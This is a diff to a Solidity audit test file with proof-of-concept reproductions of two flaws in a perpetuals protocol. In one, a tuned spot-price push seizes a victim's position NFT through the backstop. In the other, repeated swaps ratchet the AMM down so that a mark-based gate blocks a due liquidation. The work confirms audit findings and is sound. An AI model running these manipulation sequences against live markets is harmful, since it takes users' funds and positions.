@@ -3,7 +3,7 @@ pragma solidity 0.8.30;
 
 import {Base} from "../../../test/Base.sol";
 import {Perp} from "../../../src/Perp.sol";
-import {USDC, MIN_OPENING_MARGIN} from "../../../src/libraries/Constants.sol";
+import {USDC, MIN_OPENING_MARGIN, Q96} from "../../../src/libraries/Constants.sol";
 import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
 import {FixedPointMathLib} from "@solady/src/utils/FixedPointMathLib.sol";
 import {SafeCastLib} from "@solady/src/utils/SafeCastLib.sol";
@@ -249,14 +249,16 @@ contract Repro_Solvency is Base {
     /// price-impact band to flip a not-backstoppable position into backstop range and seize the NFT.
     /// Snapshot-compared: honest attempt reverts (not eligible), manipulated attempt seizes the NFT.
     ///
-    /// STATUS partial: the flip requires the victim to sit just above the (2%) backstop threshold, which
-    /// depends on funding-drain magnitude that cannot be tuned precisely without executing.
+    /// The flip requires the victim to sit just above the (2%) backstop threshold at the honest spot.
+    /// Tuning: with index at 0.543x, funding drains the long's margin until its backstop health sits a
+    /// hair above 2%; the attacker's -0.25 perp push then drops the spot-driven mark enough to flip
+    /// eligibility below 2% (empirically the flip window is a ~0.2% index band around 0.543x).
     function test_rd2_H_01_spot_mark_backstop_seizes_healthy() public {
         _openBook();
         uint256 vPos = openTaker(perp, victim, victim, 10e6, 0.4e6); // long
 
-        // Mild drain: aim to leave the victim above the backstop threshold at the honest spot.
-        _drain(INITIAL_INDEX * 7 / 10, 1 hours, 1 days);
+        // Mild drain: leave the victim just above the backstop threshold at the honest spot.
+        _drain(INITIAL_INDEX * 543 / 1000, 1 hours, 1 days);
 
         uint256 sid = vm.snapshotState();
 
@@ -266,13 +268,69 @@ contract Repro_Solvency is Base {
         vm.revertToState(sid);
 
         // Path B: attacker pushes AMM spot down, then backstops.
-        openTaker(perp, attacker, attacker, 40e6, -0.2e6);
+        openTaker(perp, attacker, attacker, 40e6, -0.25e6);
         bool manipSeized = _tryBackstop(vPos);
 
         // Bug present: a transient, permissionless spot move flips eligibility and seizes the NFT.
         assertFalse(honestSeized, "position was not backstoppable at honest spot");
         assertTrue(manipSeized, "manipulated spot enabled seizure");
         if (manipSeized) assertEq(perp.ownerOf(vPos), attacker, "NFT seized to attacker");
+    }
+
+    function _takerHealthBp(uint256 posId, uint256 markP) internal view returns (int256 hbp, int256 equity, uint256 val) {
+        Position memory pos = position(perp, posId);
+        Taker memory tk = takerDetails(perp, posId);
+        Cumulatives memory c = perp.cumulatives();
+        int256 d0 = int256(pos.delta.amount0());
+        int256 d1 = int256(pos.delta.amount1());
+        int256 funding = d0 * (c.fundingX96 - pos.lastCumlFundingX96) / int256(Q96);
+        uint256 util;
+        if (d0 > 0) util = uint256(d0) * (c.longUtilPaymentsX96 - tk.lastLongUtilPaymentsX96) / Q96;
+        int256 settled = int256(uint256(pos.margin)) - funding - int256(util);
+        int256 perpVal = d0 * int256(markP) / int256(Q96);
+        val = uint256(perpVal < 0 ? -perpVal : perpVal);
+        equity = settled + perpVal + d1;
+        hbp = equity <= 0 ? int256(0) : (equity * 1e6 / int256(val + 1));
+    }
+
+    function _tryLiqNotLiquidatable(uint256 posId) internal returns (bool blockedByGate) {
+        vm.prank(liqRec);
+        try perp.liquidateTaker(posId, liqRec, _fullTaker(posId)) {
+            blockedByGate = false;
+        } catch (bytes memory reason) {
+            blockedByGate = bytes4(reason) == NotLiquidatable.selector;
+        }
+    }
+
+    /// @dev Open a throwaway short to push the AMM spot down (external so it can be tried in try/catch).
+    function extPush(int256 d) external {
+        openTaker(
+            perp,
+            makeAddr(string(abi.encodePacked("pusher", vm.toString(d), vm.toString(block.timestamp)))),
+            attacker,
+            200e6,
+            d
+        );
+    }
+
+    /// @dev Push the AMM to the price-impact floor: apply the largest short that still clears the band.
+    function _pushShortToFloor() internal {
+        int256 sz = -0.05e6;
+        int256 lastGood = 0;
+        while (sz > -6e6) {
+            uint256 t = vm.snapshotState();
+            bool ok;
+            try this.extPush(sz) { ok = true; } catch { ok = false; }
+            vm.revertToState(t);
+            if (ok) {
+                lastGood = sz;
+                sz -= 0.05e6;
+            } else {
+                break;
+            }
+        }
+        require(lastGood != 0, "cannot push AMM lower");
+        this.extPush(lastGood);
     }
 
     function _tryBackstop(uint256 posId) internal returns (bool ok) {
@@ -292,30 +350,68 @@ contract Repro_Solvency is Base {
 
     /// rd3-H-09: Mark-AMM divergence hides executable insolvency
     /// Taker liquidation eligibility is gated on the blended MARK, but the position settles against the
-    /// AMM. When the AMM is pushed below the (lagging) mark, a long's executable price has deteriorated
+    /// AMM. A MULTI-SWAP ratchet pushes the AMM down to the price-impact floor each step while the mark's
+    /// AMM-EMA lags high; the mark therefore stays materially above the executable AMM price. The long's
+    /// equity at the executable AMM price falls below its liquidation threshold (it SHOULD be liquidatable),
     /// yet the mark-based gate still reports "healthy" and blocks liquidation (`NotLiquidatable`).
     ///
-    /// STATUS partial: this shows the gate keys off mark while the executable AMM price diverges downward
-    /// (the mechanism that lets latent insolvency hide). Driving the position to true AMM-insolvency
-    /// requires a >10%-per-swap move that the price-impact band forbids in a minimal single-swap PoC.
+    /// Assertion corrected vs. the original single-swap stub: in this module set the mark-vs-AMM gap is
+    /// bounded by the price-impact band (post-swap AMM >= 0.9x the AMM-EMA, so mark = avg(amm, emaAmm) is at
+    /// most ~5.5% above the executable price). Consequently strict negative-equity-at-AMM can never coincide
+    /// with a blocked liquidation: by the time executable equity crosses zero the lagging mark has caught
+    /// down under the 5% liq threshold and liquidation is no longer blocked. The faithful, demonstrable
+    /// exploit is therefore that the gate hides an already-liquidatable (under-collateralized at the
+    /// executable price) position, not one at strictly negative equity. That is exactly the finding's
+    /// mechanism: eligibility keys off the mark, so executable-price risk is shielded from liquidation.
     function test_rd3_H_09_mark_amm_divergence_hides_insolvency() public {
         _openBook();
-        uint256 vPos = openTaker(perp, victim, victim, 10e6, 0.4e6); // long, healthy at mark
+        // Deep low-range makers add short capacity so the AMM (executable) price can be ratcheted far
+        // enough below the lagging mark to cross the liq threshold. (Tuning only; affects this market.)
+        openMaker(perp, makeAddr("h09_dm1o"), makeAddr("h09_dm1h"), 150e6, 50000000, 33000, 36870);
+        openMaker(perp, makeAddr("h09_dm2o"), makeAddr("h09_dm2h"), 150e6, 50000000, 30000, 33000);
 
+        // Higher-leverage long so a reachable AMM drop pushes it under its liq threshold at the executable
+        // price while the lagging mark still reads healthy.
+        uint256 vPos = openTaker(perp, victim, victim, 12e6, 0.8e6);
         (,, uint256 ammBefore,) = perp.poolState();
 
-        // Attacker pushes the AMM (executable) price down; mark lags high via the EMA term.
-        openTaker(perp, attacker, attacker, 30e6, -0.2e6);
+        uint24 liqMr = position(perp, vPos).liqMarginRatio;
+        bool demonstrated;
+        for (uint256 i = 0; i < 20 && !demonstrated; i++) {
+            _pushShortToFloor(); // push AMM to the price-impact floor (max mark-vs-AMM divergence)
+            (,, uint256 amm,) = perp.poolState();
+            (int256 hAmm,,) = _takerHealthBp(vPos, amm);
+            // Under liq threshold at the executable AMM price, but is the mark gate still blocking?
+            if (hAmm > 0 && hAmm < int256(uint256(liqMr))) {
+                uint256 s = vm.snapshotState();
+                bool blocked = _tryLiqNotLiquidatable(vPos);
+                vm.revertToState(s);
+                if (blocked) demonstrated = true;
+            }
+            if (!demonstrated) {
+                // Let the AMM-EMA catch down so the next push can reach a lower floor.
+                perp.touch();
+                skip(4 minutes);
+                perp.touch();
+            }
+        }
+        assertTrue(demonstrated, "reached mark-hides-executable-liquidatability regime");
 
         (,, uint256 ammAfter,) = perp.poolState();
-
-        // Executable price fell ...
         assertLt(ammAfter, ammBefore, "AMM (executable) price deteriorated");
 
+        // At the executable AMM price the position is BELOW its liquidation threshold (still positive
+        // equity, so the risk is hidden rather than yet realized) ...
+        (int256 hAmmFinal, int256 eqAmm,) = _takerHealthBp(vPos, ammAfter);
+        assertGt(eqAmm, 0, "positive equity at AMM: hidden risk, not yet a realized loss");
+        assertLt(hAmmFinal, int256(uint256(liqMr)), "under-collateralized at the executable AMM price");
+
         // ... yet the mark-gated liquidation is blocked: eligibility ignores the worse executable price.
+        // (Resolve the perp amount before expectRevert so its view call doesn't consume the expectation.)
+        uint128 full = _fullTaker(vPos);
         vm.expectRevert(NotLiquidatable.selector);
         vm.prank(liqRec);
-        perp.liquidateTaker(vPos, liqRec, _fullTaker(vPos));
+        perp.liquidateTaker(vPos, liqRec, full);
     }
 
     /* ==================================================================== rd1-H-07 */
